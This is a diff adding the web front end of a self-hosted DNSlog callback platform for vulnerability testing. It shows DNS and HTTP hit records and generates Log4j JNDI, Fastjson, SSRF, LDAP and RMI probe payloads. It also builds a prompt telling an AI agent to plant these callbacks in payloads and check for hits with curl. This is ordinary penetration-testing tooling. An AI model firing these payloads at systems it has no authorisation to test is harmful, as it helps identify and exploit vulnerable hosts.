@@ -1,0 +1,645 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DNSlog</title>
+<meta name="keywords" content="dnslog">
+<meta name="description" content="dnslog">
+<script>
+(function () {
+  try {
+    var t = localStorage.getItem('theme');
+    if (!t) t = matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+    document.documentElement.setAttribute('data-theme', t);
+  } catch (e) {}
+})();
+</script>
+<style>
+  :root {
+    color-scheme: light;
+    --bg: #f4f7fb;
+    --bg-glow: rgba(74, 144, 217, .12);
+    --card: #ffffff;
+    --text: #1d2a3a;
+    --muted: #74839a;
+    --primary: #3d7fd4;
+    --primary-strong: #2f6cb8;
+    --primary-soft: #e9f2fc;
+    --border: #e3e9f2;
+    --hairline: #eef2f8;
+    --accent: #a8d4f5;
+    --danger: #e05252;
+    --danger-strong: #c74343;
+    --code-bg: #f2f5f9;
+    --detail-bg: #f6fafd;
+    --ring: rgba(61, 127, 212, .18);
+    --dns-bg: #e9f2fc; --dns-tx: #2f6cb8; --dns-bd: #c8ddf4;
+    --http-bg: #fdf3e2; --http-tx: #b0721a; --http-bd: #f3ddb4;
+    --shadow-sm: 0 1px 2px rgba(29, 42, 58, .05), 0 2px 10px rgba(29, 42, 58, .05);
+    --shadow: 0 1px 2px rgba(29, 42, 58, .05), 0 10px 32px rgba(29, 42, 58, .10);
+    --toast-bg: rgba(35, 48, 68, .94);
+  }
+  html[data-theme="dark"] {
+    color-scheme: dark;
+    --bg: #0b0f17;
+    --bg-glow: rgba(64, 118, 200, .13);
+    --card: #131a26;
+    --text: #dde5f1;
+    --muted: #94a3b9;
+    --primary: #5c9fe6;
+    --primary-strong: #79b3f2;
+    --primary-soft: #1c2b43;
+    --border: #243044;
+    --hairline: #222d42;
+    --accent: #2e4a75;
+    --danger: #d95c5c;
+    --danger-strong: #e87474;
+    --code-bg: #0f1622;
+    --detail-bg: #182134;
+    --ring: rgba(92, 159, 230, .25);
+    --dns-bg: #1c2b43; --dns-tx: #8cc0f2; --dns-bd: #2c4265;
+    --http-bg: #372a12; --http-tx: #e8b366; --http-bd: #57431d;
+    --shadow-sm: 0 1px 2px rgba(0, 0, 0, .25), 0 2px 10px rgba(0, 0, 0, .28);
+    --shadow: 0 1px 2px rgba(0, 0, 0, .3), 0 10px 32px rgba(0, 0, 0, .40);
+    --toast-bg: rgba(213, 226, 245, .96);
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif;
+    background: var(--bg);
+    background-image: radial-gradient(1100px 460px at 50% -8%, var(--bg-glow), transparent 70%);
+    background-attachment: fixed;
+    color: var(--text); min-height: 100vh;
+    transition: background-color .25s ease, color .25s ease;
+    -webkit-font-smoothing: antialiased;
+  }
+  .hidden { display: none !important; }
+  :focus-visible { outline: 2px solid var(--primary); outline-offset: 2px; border-radius: 4px; }
+  ::-webkit-scrollbar { width: 10px; height: 10px; }
+  ::-webkit-scrollbar-thumb {
+    background: var(--border); border-radius: 8px;
+    border: 3px solid transparent; background-clip: padding-box;
+  }
+  ::-webkit-scrollbar-track { background: transparent; }
+
+  /* 主题切换 */
+  .theme-toggle {
+    position: fixed; top: 18px; right: 18px; z-index: 50;
+    width: 40px; height: 40px; border-radius: 12px;
+    border: 1px solid var(--border); background: var(--card); color: var(--text);
+    cursor: pointer; box-shadow: var(--shadow-sm);
+    display: flex; align-items: center; justify-content: center;
+    transition: transform .2s ease, border-color .2s ease, background-color .25s ease;
+  }
+  .theme-toggle:hover { border-color: var(--primary); transform: translateY(-2px); }
+  .theme-toggle svg { width: 17px; height: 17px; }
+  html[data-theme="dark"] .theme-toggle .icon-moon { display: none; }
+  html[data-theme="light"] .theme-toggle .icon-sun { display: none; }
+
+  .container { max-width: 1000px; margin: 0 auto; padding: 28px 16px 40px; }
+
+  /* 按钮 */
+  .btn {
+    display: inline-flex; align-items: center; gap: 6px;
+    padding: 6px 14px; font-size: 12.5px; border: none; border-radius: 8px;
+    cursor: pointer; background: var(--primary); color: #fff;
+    box-shadow: var(--shadow-sm); font-weight: 500;
+    transition: background-color .15s ease, transform .1s ease, box-shadow .15s ease;
+  }
+  .btn svg { width: 13px; height: 13px; }
+  .btn:hover { background: var(--primary-strong); transform: translateY(-1px); box-shadow: var(--shadow); }
+  .btn:active { transform: translateY(0); }
+  .btn.secondary {
+    background: var(--card); color: var(--primary); border: 1px solid var(--primary);
+    box-shadow: none;
+  }
+  .btn.secondary:hover { background: var(--primary-soft); box-shadow: var(--shadow-sm); }
+  .btn.danger { background: var(--danger); }
+  .btn.danger:hover { background: var(--danger-strong); }
+
+  .toolbar { display: flex; gap: 10px; justify-content: flex-start; flex-wrap: wrap; margin: 0 0 18px; }
+
+  /* 随机域名 hero（浅色柔和版） */
+  #randDomain {
+    text-align: center; font-size: 16px; font-weight: 600;
+    color: var(--primary); background: var(--primary-soft);
+    border: 1px solid var(--accent);
+    border-radius: 12px; padding: 13px; margin-bottom: 12px; word-break: break-all;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    letter-spacing: .02em;
+  }
+
+  /* payload 快捷面板 */
+  #payloads {
+    display: flex; flex-direction: column; gap: 10px; align-items: flex-start;
+    margin: 0 0 20px; padding: 13px 16px;
+    background: var(--card); border: 1px solid var(--border);
+    border-radius: 12px; box-shadow: var(--shadow-sm);
+  }
+  .pl-row { display: flex; align-items: center; gap: 10px; max-width: 100%; }
+  .pl-label {
+    font-size: 11px; color: var(--muted); background: var(--bg);
+    border: 1px solid var(--border); border-radius: 999px;
+    padding: 2px 10px; min-width: 76px; text-align: center; flex-shrink: 0;
+  }
+  .pl-row code {
+    background: var(--code-bg); color: var(--text);
+    border: 1px solid var(--border); border-radius: 6px; padding: 3px 10px;
+    font-size: 12px; word-break: break-all;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  }
+
+  /* 小节标题 */
+  .section-head {
+    display: flex; align-items: center; justify-content: space-between;
+    flex-wrap: wrap; gap: 8px;
+    margin: 0 2px 10px;
+  }
+  .section-head h2 { font-size: 13px; font-weight: 600; letter-spacing: .02em; }
+  .chip-time { color: var(--muted); font-weight: 400; }
+  .filters { display: flex; align-items: center; gap: 6px; }
+  .chip {
+    font-size: 12px; padding: 3px 12px; border-radius: 999px; cursor: pointer;
+    background: var(--card); color: var(--muted); border: 1px solid var(--border);
+    transition: color .15s ease, background-color .15s ease, border-color .15s ease;
+  }
+  .chip:hover { color: var(--primary); }
+  .chip.active {
+    background: var(--primary-soft); color: var(--primary); border-color: var(--primary);
+  }
+  .count-chip {
+    font-size: 12px; color: var(--text); font-weight: 500; background: var(--card);
+    border: 1px solid var(--border); border-radius: 999px; padding: 2px 12px;
+  }
+
+  /* 表格 */
+  .table-wrap {
+    border: 1px solid var(--border); border-radius: 12px;
+    overflow: auto; max-height: 62vh;
+    box-shadow: var(--shadow-sm); background: var(--card);
+  }
+  table.records { width: 100%; border-collapse: collapse; table-layout: fixed; }
+  table.records th {
+    position: sticky; top: 0; z-index: 1;
+    background: var(--card); color: var(--muted);
+    padding: 11px 8px; font-size: 11px; font-weight: 600;
+    text-transform: uppercase; letter-spacing: .08em; text-align: center;
+    border-bottom: 1px solid var(--border);
+  }
+  table.records td {
+    padding: 10px 8px; font-size: 13px; text-align: center;
+    border-top: 1px solid var(--hairline);
+    overflow: hidden; text-overflow: ellipsis; white-space: nowrap;
+  }
+  table.records tbody tr:first-child td { border-top: none; }
+  table.records tbody tr:not(.detail):hover td { background: var(--primary-soft); }
+  table.records td.sub {
+    text-align: left;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 12.5px;
+  }
+  table.records td.sub:hover { white-space: normal; word-break: break-all; }
+  table.records tr.empty td { color: var(--muted); padding: 44px; letter-spacing: 2px; font-size: 12px; }
+  table.records a.req-toggle {
+    font-size: 11px; color: var(--primary); text-decoration: none; margin-left: 6px;
+    font-family: -apple-system, "PingFang SC", sans-serif;
+  }
+  table.records a.req-toggle:hover { text-decoration: underline; text-underline-offset: 3px; }
+  table.records tr.detail td {
+    background: var(--detail-bg); text-align: left;
+    overflow: visible; white-space: normal;
+  }
+  table.records tr.detail td:hover { background: var(--detail-bg); }
+  table.records pre {
+    margin: 0; white-space: pre-wrap; word-break: break-all;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 12px; line-height: 1.65;
+    background: var(--code-bg); border: 1px solid var(--hairline);
+    border-radius: 8px; padding: 10px 12px;
+  }
+
+  /* 类型徽章 */
+  .badge {
+    display: inline-block; font-size: 11px; font-weight: 600;
+    padding: 2px 10px; border-radius: 999px; letter-spacing: .03em;
+  }
+  .type-dns  { background: var(--dns-bg);  color: var(--dns-tx);  border: 1px solid var(--dns-bd); }
+  .type-http { background: var(--http-bg); color: var(--http-tx); border: 1px solid var(--http-bd); }
+  .type-ldap, .type-rmi { background: var(--code-bg); color: var(--muted); border: 1px solid var(--border); }
+
+  footer { text-align: center; color: var(--muted); font-size: 12px; padding: 26px 0 34px; }
+
+  /* 空值占位 */
+  .na { color: var(--muted); }
+
+  /* toast 提示 */
+  #toast {
+    position: fixed; top: 24px; left: 50%; transform: translateX(-50%) translateY(-8px);
+    background: var(--toast-bg); color: #fff; font-size: 13px; padding: 10px 22px;
+    border-radius: 10px; opacity: 0; transition: opacity .25s ease, transform .25s ease;
+    pointer-events: none; z-index: 99; box-shadow: var(--shadow);
+  }
+  html[data-theme="dark"] #toast { color: #1d2a3a; }
+  #toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+  /* 移动端 */
+  @media (max-width: 640px) {
+    .container { padding: 22px 10px 30px; }
+    .toolbar { gap: 8px; }
+    table.records { min-width: 620px; }
+  }
+</style>
+</head>
+<body>
+
+<button id="themeBtn" class="theme-toggle" title="切换主题">
+  <svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>
+  <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41"/></svg>
+</button>
+
+<div id="app" class="hidden">
+  <div class="container">
+    <div class="toolbar">
+      <button id="refreshBtn" class="btn">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12a9 9 0 1 1-2.64-6.36"/><path d="M21 3v6h-6"/></svg>
+        刷新记录
+      </button>
+      <button id="genBtn" class="btn secondary">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
+        复制随机子域名
+      </button>
+      <button id="promptBtn" class="btn secondary">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M4 17l6-6-6-6"/><path d="M12 19h8"/></svg>
+        复制提示词
+      </button>
+      <button id="clearBtn" class="btn danger">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 6h18"/><path d="M8 6V4a2 2 0 0 1 2-2h4a2 2 0 0 1 2 2v2"/><path d="M19 6v14a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V6"/></svg>
+        清空记录
+      </button>
+    </div>
+
+    <div id="randDomain" class="hidden"></div>
+    <div id="payloads" class="hidden"></div>
+
+    <div class="section-head">
+      <h2>DNS Query Records</h2>
+      <div class="filters">
+        <button class="chip active" data-filter="all">全部</button>
+        <button class="chip" data-filter="DNS">DNS</button>
+        <button class="chip" data-filter="HTTP">HTTP</button>
+        <span class="count-chip" id="recordCount">0 条</span>
+      </div>
+    </div>
+    <div class="table-wrap">
+      <table class="records">
+        <thead>
+          <tr>
+            <th style="width:38%">DNS Query Record</th>
+            <th style="width:10%">Type</th>
+            <th style="width:16%">IP Address</th>
+            <th style="width:12%">归属地</th>
+            <th style="width:18%">时间</th>
+          </tr>
+        </thead>
+        <tbody id="recordBody">
+          <tr class="empty"><td colspan="5">No Data</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+  <footer>DNSlog</footer>
+</div>
+
+<div id="toast"></div>
+
+<script>
+(function () {
+  'use strict';
+
+  function $(id) { return document.getElementById(id); }
+
+  // ---- 主题 ----
+  function applyTheme(t) {
+    document.documentElement.setAttribute('data-theme', t);
+    var b = $('themeBtn');
+    if (b) b.title = t === 'dark' ? '切换到白天模式' : '切换到夜间模式';
+  }
+
+  applyTheme(document.documentElement.getAttribute('data-theme') || 'light');
+  $('themeBtn').addEventListener('click', function () {
+    var next = document.documentElement.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+    applyTheme(next);
+    try { localStorage.setItem('theme', next); } catch (e) {}
+  });
+  // 未手动选择过时跟随系统切换
+  matchMedia('(prefers-color-scheme: dark)').addEventListener('change', function (e) {
+    try { if (!localStorage.getItem('theme')) applyTheme(e.matches ? 'dark' : 'light'); } catch (err) {}
+  });
+
+  var state = {
+    token: null,
+    subdomain: '',
+    domain: '',
+    filter: 'all',
+    timer: null,
+    inFlight: false
+  };
+
+  // ---- 工具 ----
+  function pad(n) { return n < 10 ? '0' + n : '' + n; }
+
+  function toast(msg) {
+    var t = $('toast');
+    t.textContent = msg;
+    t.classList.add('show');
+    setTimeout(function () { t.classList.remove('show'); }, 1600);
+  }
+
+  function fmtTime(ts) {
+    var d = new Date(ts * 1000);
+    return pad(d.getMonth() + 1) + '-' + pad(d.getDate()) + ' ' +
+      pad(d.getHours()) + ':' + pad(d.getMinutes()) + ':' + pad(d.getSeconds());
+  }
+
+  function randomStr(len) {
+    var chars = 'abcdefhijkmnprstwxyz1234567890';
+    var s = '';
+    for (var i = 0; i < len; i++) s += chars.charAt(Math.floor(Math.random() * chars.length));
+    return s;
+  }
+
+  function copyText(text) {
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      return navigator.clipboard.writeText(text).then(function () { return true; })
+        .catch(function () { return legacyCopy(text); });
+    }
+    return Promise.resolve(legacyCopy(text));
+  }
+
+  function legacyCopy(text) {
+    var ta = document.createElement('textarea');
+    ta.value = text;
+    ta.style.position = 'fixed';
+    ta.style.opacity = '0';
+    document.body.appendChild(ta);
+    ta.select();
+    var ok = false;
+    try { ok = document.execCommand('copy'); } catch (e) { ok = false; }
+    document.body.removeChild(ta);
+    return ok;
+  }
+
+  // 与 demo 行为一致：token 失效即清缓存重载（重新弹窗）
+  function tokenInvalid() {
+    alert('token错误');
+    localStorage.clear();
+    location.reload();
+  }
+
+  function startPolling() {
+    if (state.timer) clearInterval(state.timer);
+    state.timer = setInterval(refresh, 3000);
+  }
+
+  // ---- API ----
+  function api(path, options) {
+    options = options || {};
+    options.headers = Object.assign({ 'Content-Type': 'application/json' }, options.headers || {});
+    if (state.token) options.headers['token'] = state.token;
+    return fetch(path, options).then(function (res) {
+      if (res.status === 401) { tokenInvalid(); throw new Error('unauthorized'); }
+      return res.json();
+    });
+  }
+
+  function verifyToken(token) {
+    return fetch('/api/verifyToken', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ token: token })
+    }).then(function (res) { return res.json(); });
+  }
+
+  function enter(token) {
+    verifyToken(token).then(function (body) {
+      if (body.code === 200 && body.data) {
+        state.token = body.data.token;
+        state.subdomain = body.data.subdomain;
+        state.domain = body.data.subdomain.split('.').length > 1
+          ? body.data.subdomain.split('.').slice(1).join('.')
+          : body.data.subdomain;
+        localStorage.setItem('token', state.token);
+        $('app').classList.remove('hidden');
+        refresh();
+        startPolling();
+      } else {
+        tokenInvalid();
+      }
+    }).catch(function () { tokenInvalid(); });
+  }
+
+  function refresh() {
+    if (state.inFlight || !state.token) return;
+    state.inFlight = true;
+    api('/api/getDnsData').then(function (body) {
+      if (body.code === 200) renderRecords(body.data || []);
+    }).catch(function () { /* 静默，下轮轮询重试 */ })
+      .finally(function () { state.inFlight = false; });
+  }
+
+  function clearRecords() {
+    if (!confirm('确定清空所有记录？')) return;
+    api('/api/clean').then(function (body) {
+      if (body.code === 200) {
+        renderRecords([]);
+        $('randDomain').classList.add('hidden');
+        $('payloads').classList.add('hidden');
+      }
+    }).catch(function () {});
+  }
+
+  function generatePayload() {
+    var rand = randomStr(5) + '.' + state.subdomain;
+    copyText(rand).then(function (ok) {
+      $('randDomain').textContent = rand;
+      $('randDomain').classList.remove('hidden');
+      var label = state.subdomain.split('.')[0];
+      var host = location.host;
+      var payloads = $('payloads');
+      payloads.textContent = '';
+      [['Log4j', '${jndi:ldap://' + rand + ':9999/aaa}'],
+       ['Fastjson', '{"@type":"java.net.Inet4Address","val":"' + rand + '"}'],
+       ['SSRF', location.protocol + '//' + host + '/' + label + '/' + randomStr(5)],
+       ['LDAP', 'ldap://' + host + '/' + label],
+       ['RMI', 'rmi://' + host + '/' + label]
+      ].forEach(function (item) {
+        var line = document.createElement('div');
+        line.className = 'pl-row';
+        var name = document.createElement('span');
+        name.className = 'pl-label';
+        name.textContent = item[0];
+        var code = document.createElement('code');
+        code.textContent = item[1];
+        line.appendChild(name);
+        line.appendChild(code);
+        payloads.appendChild(line);
+      });
+      payloads.classList.remove('hidden');
+      toast(ok ? '已复制: ' + rand : '复制失败，请手动复制 ' + rand);
+    });
+  }
+
+  function buildAgentPrompt() {
+    var origin = location.origin;
+    var label = state.subdomain.split('.')[0];
+    return [
+      '你可以使用以下 DNSlog 平台检测盲注、SSRF、回连类漏洞，请在需要时按此接入：',
+      '',
+      '## 平台信息',
+      '- Web 地址: ' + origin,
+      '- API Token: ' + state.token,
+      '- 我的子域名: ' + state.subdomain + '（所有测试域名都在它之下）',
+      '- HTTP 回连格式: ' + origin + '/' + label + '/<随机串>',
+      '',
+      '## 使用流程',
+      '1. 每个测试点生成独立随机子域名: <随机5-8位小写字母数字>.' + state.subdomain,
+      '2. 将其嵌入 payload（DNS 外带: Log4j/Fastjson/RCE 等；HTTP 回连: ' + origin + '/' + label + '/<随机串>）',
+      '3. 触发后验证是否回连:',
+      '   curl -s -X POST ' + origin + '/api/verifyDns -H "token: ' + state.token + '" -H "content-type: application/json" -d \'{"query":"<完整随机子域名>"}\'',
+      '   返回 code=200 且 data 非空即为已回连（HTTP 回连用 /api/verifyHttp，query 传路径）',
+      '4. 查看全部记录: curl -s ' + origin + '/api/getDnsData -H "token: ' + state.token + '"',
+      '',
+      '## API 一览（除 verifyToken 外均需请求头 token: ' + state.token + '）',
+      '- POST /api/verifyToken {"token":"..."} → 校验 token，返回子域名',
+      '- GET  /api/getDnsData → 全部记录（DNS + HTTP）',
+      '- POST /api/verifyDns {"query":"<子域名>"} → 验证单条 DNS 回连',
+      '- POST /api/bulkVerifyDns {"subdomain":["..."]} → 批量验证，返回已回连列表',
+      '- POST /api/verifyHttp {"query":"<路径>"} → 验证单条 HTTP 回连',
+      '- POST /api/bulkVerifyHttp {"query":["..."]} → 批量验证',
+      '- GET  /api/clean → 清空我的记录',
+      '',
+      '注意：请始终用随机子域名区分不同测试点，避免相互污染；批量场景优先使用 bulk 接口。'
+    ].join('\n');
+  }
+
+  function copyAgentPrompt() {
+    copyText(buildAgentPrompt()).then(function (ok) {
+      toast(ok ? '提示词已复制，可直接粘贴给 Agent' : '复制失败');
+    });
+  }
+
+  // ---- 渲染（全部使用 textContent，不使用 innerHTML） ----
+  function renderRecords(records) {
+    var list = state.filter === 'all'
+      ? records
+      : records.filter(function (r) { return r.Type === state.filter; });
+    var now = new Date();
+    var chip = $('recordCount');
+    chip.textContent = '';
+    chip.append(list.length + ' 条 · ');
+    var timePart = document.createElement('span');
+    timePart.className = 'chip-time';
+    timePart.textContent = pad(now.getHours()) + ':' + pad(now.getMinutes()) + ':' + pad(now.getSeconds());
+    chip.appendChild(timePart);
+    var tbody = $('recordBody');
+    tbody.textContent = '';
+    if (!list.length) {
+      var tr = document.createElement('tr');
+      tr.className = 'empty';
+      var td = document.createElement('td');
+      td.colSpan = 5;
+      td.textContent = 'No Data';
+      tr.appendChild(td);
+      tbody.appendChild(tr);
+      return;
+    }
+    list.forEach(function (r, i) {
+      var key = r.Subdomain + '|' + r.Time + '|' + i;
+      tbody.appendChild(buildRow(r, key));
+      if (r.Type === 'HTTP' && r.Request) tbody.appendChild(buildDetailRow(r, key));
+    });
+  }
+
+  function buildRow(r, key) {
+    var tr = document.createElement('tr');
+    tr.dataset.key = key;
+
+    var tdSub = document.createElement('td');
+    tdSub.className = 'sub';
+    tdSub.textContent = r.Subdomain;
+    if (r.Type === 'HTTP' && r.Request) {
+      var toggle = document.createElement('a');
+      toggle.href = '#';
+      toggle.className = 'req-toggle';
+      toggle.textContent = '[报文]';
+      toggle.addEventListener('click', function (e) {
+        e.preventDefault();
+        var detail = document.querySelector('tr.detail[data-key="' + key + '"]');
+        if (detail) detail.classList.toggle('hidden');
+      });
+      tdSub.appendChild(toggle);
+    }
+    tr.appendChild(tdSub);
+
+    var tdType = document.createElement('td');
+    var badge = document.createElement('span');
+    badge.className = 'badge type-' + String(r.Type || '').toLowerCase();
+    badge.textContent = r.Type;
+    tdType.appendChild(badge);
+    tr.appendChild(tdType);
+
+    [r.Ipaddress, r.IpLocation, fmtTime(r.Time)].forEach(function (v, i) {
+      var td = document.createElement('td');
+      if (i === 1 && !v) {
+        var na = document.createElement('span');
+        na.className = 'na';
+        na.textContent = '—';
+        td.appendChild(na);
+      } else {
+        td.textContent = v;
+      }
+      tr.appendChild(td);
+    });
+    return tr;
+  }
+
+  function buildDetailRow(r, key) {
+    var tr = document.createElement('tr');
+    tr.className = 'detail hidden';
+    tr.dataset.key = key;
+    var td = document.createElement('td');
+    td.colSpan = 5;
+    var pre = document.createElement('pre');
+    pre.textContent = r.Request;
+    td.appendChild(pre);
+    tr.appendChild(td);
+    return tr;
+  }
+
+  // ---- 事件绑定 ----
+  $('refreshBtn').addEventListener('click', refresh);
+  $('clearBtn').addEventListener('click', clearRecords);
+  $('genBtn').addEventListener('click', generatePayload);
+  $('promptBtn').addEventListener('click', copyAgentPrompt);
+  document.querySelectorAll('.filters .chip').forEach(function (chip) {
+    chip.addEventListener('click', function () {
+      document.querySelectorAll('.filters .chip').forEach(function (c) { c.classList.remove('active'); });
+      chip.classList.add('active');
+      state.filter = chip.dataset.filter;
+      refresh();
+    });
+  });
+
+  // ---- 启动：与 demo 一致，原生弹窗输入 token ----
+  var saved = localStorage.getItem('token');
+  if (saved) {
+    enter(saved);
+  } else {
+    var token = prompt('请输入Token');
+    if (token) enter(token);
+  }
+})();
+</script>
+</body>
+</html>
